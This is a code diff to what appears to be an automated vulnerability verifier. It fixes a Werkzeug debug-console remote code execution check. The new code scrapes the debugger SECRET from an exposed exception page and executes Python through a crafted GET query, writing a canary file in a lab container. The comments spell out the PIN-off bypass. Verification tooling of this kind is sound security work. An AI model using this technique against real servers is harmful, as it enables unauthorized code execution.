@@ -13487,37 +13487,49 @@ def verify_generic_werkzeug_debug_rce(
 
             step(f"debugger expuesto en {debugger_endpoint} → intentando ejecutar código Python...")
 
-            # Step 2: Try console without PIN (WERKZEUG_DEBUG_PIN=off)
-            # Always use /__debugger__/console regardless of which endpoint showed the debug page
-            _console_ep = "/__debugger__/console?__debugger__=yes"
+            # Step 2: Try console without PIN (WERKZEUG_DEBUG_PIN=off).
+            # There is no real "/__debugger__/console" route in werkzeug -- DebuggedApplication
+            # is WSGI middleware that intercepts ANY request carrying __debugger__=yes in the
+            # query string, on ANY path. The exception page itself (the one that showed
+            # "debugger"/"traceback" in Step 0/1) embeds the per-process SECRET as a JS literal
+            # (`SECRET = "..."`) and, when WERKZEUG_DEBUG_PIN=off, `EVALEX_TRUSTED = true` --
+            # meaning no PIN is asked for at all. Real code execution is a GET (not POST) to
+            # that same page's URL with cmd/frm/s as query params, confirmed against a live
+            # flask==2.3.3/werkzeug==2.3.8 instance built from this exact verifier's own
+            # Dockerfile recipe (debug=True, use_reloader=False): `GET /?__debugger__=yes&
+            # cmd=1+1&frm=0&s=<secret>` executed and returned the real result. The previous
+            # implementation here POSTed form data to a fabricated console path and only ever
+            # got a 404/no-op, misreporting a working PIN-off bypass as "PIN active and
+            # uncomputable" even when no PIN was needed at all.
+            _exc_url = boot.base_url + (_debug_page_found_at or debugger_endpoint)
             _code_to_exec = f"import os; os.system('echo {_canary} > /tmp/wz_canary.txt')"
 
             _console_secret = None
             try:
-                r_console = _rq.get(boot.base_url + _console_ep, timeout=10)
-                _has_console = r_console.status_code == 200 and "console" in r_console.text.lower()
-                # Extract the console SECRET from HTML — Werkzeug embeds it as:
-                # SECRET = "hexstring" or var SECRET = "hexstring" or "SECRET":"hexstring"
+                r_exc_page = _rq.get(_exc_url, timeout=10)
+                _has_console = (r_exc_page.status_code in (200, 500) and
+                                 "debugger" in (r_exc_page.text or "").lower())
                 if _has_console:
                     import re as _re_wz
-                    _m_secret = _re_wz.search(r'SECRET\s*[=:]\s*["\']([0-9a-fA-F]{16,})["\']',
-                                              r_console.text)
+                    # Werkzeug emits this as `SECRET = "base64ish-string"` -- not necessarily
+                    # pure hex (it's os.urandom(). hex() in modern versions, but older/vendored
+                    # forks have used other charsets), so match any quoted token after SECRET.
+                    _m_secret = _re_wz.search(r'SECRET\s*=\s*["\']([^"\']{10,})["\']',
+                                              r_exc_page.text or "")
                     if _m_secret:
                         _console_secret = _m_secret.group(1)
                         step(f"[werkzeug-debug] console secret extraído: {_console_secret[:8]}…")
             except Exception:
                 _has_console = False
 
-            if _has_console:
-                # Try to execute code via console POST, including s= secret if found
+            if _has_console and _console_secret:
+                # Real execution: GET with __debugger__/cmd/frm/s as query params on the same
+                # URL that showed the debugger page -- not a POST, not a separate console path.
                 try:
-                    _post_data: dict = {"cmd": _code_to_exec}
-                    if _console_secret:
-                        _post_data["s"] = _console_secret
-                    r_exec = _rq.post(
-                        boot.base_url + _console_ep,
-                        data=_post_data,
-                        headers={"Content-Type": "application/x-www-form-urlencoded"},
+                    r_exec = _rq.get(
+                        _exc_url,
+                        params={"__debugger__": "yes", "cmd": _code_to_exec,
+                                "frm": "0", "s": _console_secret},
                         timeout=15,
                     )
                     _check = lab.exec_in_container("cat /tmp/wz_canary.txt 2>/dev/null")
@@ -13526,7 +13538,7 @@ def verify_generic_werkzeug_debug_rce(
                         res.ok = True
                         res.evidence.update({
                             "debugger_endpoint": debugger_endpoint,
-                            "console_endpoint": _console_ep,
+                            "console_endpoint": _exc_url,
                             "pin_required": False,
                             "code_executed": _code_to_exec,
                             "canary": _canary,
@@ -13535,7 +13547,7 @@ def verify_generic_werkzeug_debug_rce(
                         step(f"VERIFICADO — Werkzeug debug console RCE (sin PIN): canario '{_canary}' ejecutado")
                         return res
                 except Exception as e:
-                    step(f"  error POST a console: {e}")
+                    step(f"  error ejecutando via consola: {e}")
 
             # Step 3: Try to compute PIN from container internals.
             # werkzeug's real get_pin_and_cookie_name() hashes probably_public_bits
